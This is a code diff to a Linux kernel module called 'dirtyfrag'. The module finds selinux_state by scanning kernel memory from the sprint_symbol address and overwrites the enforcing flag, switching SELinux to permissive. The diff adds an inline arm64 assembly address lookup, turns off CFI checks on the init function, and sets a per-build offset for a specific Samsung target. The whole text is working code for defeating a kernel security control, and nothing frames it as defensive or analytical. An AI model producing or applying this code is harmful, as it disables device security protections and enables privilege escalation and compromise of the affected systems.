@@ -12,12 +12,27 @@ extern int sprint_symbol(char *buffer, unsigned long address);
 
 typedef unsigned long (*kallsyms_lookup_name_t)(const char *name);
 
-static unsigned long sprint_symbol_addr = (unsigned long)&sprint_symbol;
+static unsigned long get_sprint_symbol_address(void)
+{
+	unsigned long address;
+	asm volatile("adrp %0, sprint_symbol; add %0, %0, :lo12:sprint_symbol"
+		     : "=&r"(address));
+	return address;
+}
 
 static unsigned long (*kln_addr)(const char *name);
 
 #define SCAN_STRIDE	4UL
 #define SCAN_MAX	(4UL * 1024UL * 1024UL / SCAN_STRIDE) /* 1M iters, 4 MB */
+
+#ifdef CONFIG_SEC_R9Q_PROJECT
+#if !defined(CONFIG_MACH_R9Q_EUR_OPENX) || !defined(CONFIG_SECURITY_SELINUX_DEVELOP)
+#error Target SELinux layout has not been verified
+#endif
+#define SELINUX_ENFORCING_OFFSET 1
+#else
+#define SELINUX_ENFORCING_OFFSET 0
+#endif
 
 static int name_is(const char *buf, const char *want)
 {
@@ -54,10 +69,10 @@ static unsigned long scan_one_dir(unsigned long start, int dir)
 	return 0;
 }
 
-static int __init dirtyfrag_init(void)
+static int __init __attribute__((no_sanitize("cfi"))) dirtyfrag_init(void)
 {
 	char buf[256];
-	unsigned long anchor = sprint_symbol_addr;
+	unsigned long anchor = get_sprint_symbol_address();
 	unsigned long found = 0;
 	unsigned long sstate;
 
@@ -83,8 +98,8 @@ static int __init dirtyfrag_init(void)
 		pr_err("dirtyfrag: selinux_state unresolved, aborting\n");
 		return -ENODEV;
 	}
-	/* struct selinux_state.enforcing is the first field; one NUL byte. */
-	*(volatile unsigned char *)sstate = 0;
+	/* The exact target build supplies its verified enforcing-field offset. */
+	*(volatile unsigned char *)(sstate + SELINUX_ENFORCING_OFFSET) = 0;
 
 	pr_info("dirtyfrag: Successfully set selinux permissive.\n");
 	/* Return random error to unload module. */
